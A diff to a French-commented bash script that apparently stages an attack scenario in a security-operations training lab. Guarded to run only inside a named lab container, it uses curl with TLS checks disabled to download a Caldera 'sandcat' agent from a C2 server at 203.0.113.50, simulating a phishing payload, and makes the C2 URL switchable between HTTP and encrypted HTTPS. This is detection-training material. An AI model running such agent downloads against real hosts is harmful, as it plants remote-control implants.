@@ -24,8 +24,12 @@ set -euo pipefail
 # --- Configuration ---
 readonly VICTIM_HOST="host4"               # nom d'hôte attendu à l'intérieur du conteneur
 readonly VICTIM_CTR="secres-soc-host4"     # nom du conteneur côté hôte (préfixe-labo-noeud)
-readonly C2_SERVER="http://203.0.113.50:8888"
-readonly AGENT_GROUP="red"
+# C2_SERVER surchargeable par l'environnement pour la démo du C2 chiffré :
+#   C2_SERVER=https://203.0.113.50:8443 ./scripts/attaque/apt-victim-setup.sh
+# HTTP (8888) par défaut : conserve la détection par URI (balise/exfil) et donc
+# les réponses actives. HTTPS (8443) illustre le canal chiffré (détecté par TLS).
+C2_SERVER="${C2_SERVER:-http://203.0.113.50:8888}"
+AGENT_GROUP="${AGENT_GROUP:-red}"
 readonly AGENT_PATH="/tmp/sandcat"
 
 refuse() { echo "REFUS : $1" >&2; exit 2; }
@@ -40,7 +44,10 @@ if [ "$(uname -n)" != "$VICTIM_HOST" ]; then
     docker inspect "$VICTIM_CTR" >/dev/null 2>&1 \
         || refuse "conteneur $VICTIM_CTR introuvable (le labo est-il démarré ?)."
     echo "Hôte détecté : injection du scénario dans $VICTIM_CTR via docker exec..."
-    exec docker exec -i "$VICTIM_CTR" bash -s < "$0"
+    # On propage la cible C2 et le groupe à l'intérieur du conteneur (le script
+    # se relit lui-même depuis stdin, l'environnement ne suit pas sans -e).
+    exec docker exec -e "C2_SERVER=$C2_SERVER" -e "AGENT_GROUP=$AGENT_GROUP" \
+        -i "$VICTIM_CTR" bash -s < "$0"
 fi
 
 echo "[1/2] Récupération de l'agent depuis le C2 ($C2_SERVER)"
@@ -50,7 +57,7 @@ pkill -f "$AGENT_PATH" 2>/dev/null || true
 sleep 1
 rm -f "$AGENT_PATH" 2>/dev/null || true
 # Modélise l'ouverture d'une pièce jointe de phishing qui télécharge la charge.
-curl -s -X POST \
+curl -s -k -X POST \
     -H "file:sandcat.go" \
     -H "platform:linux" \
     "$C2_SERVER/file/download" > "$AGENT_PATH"
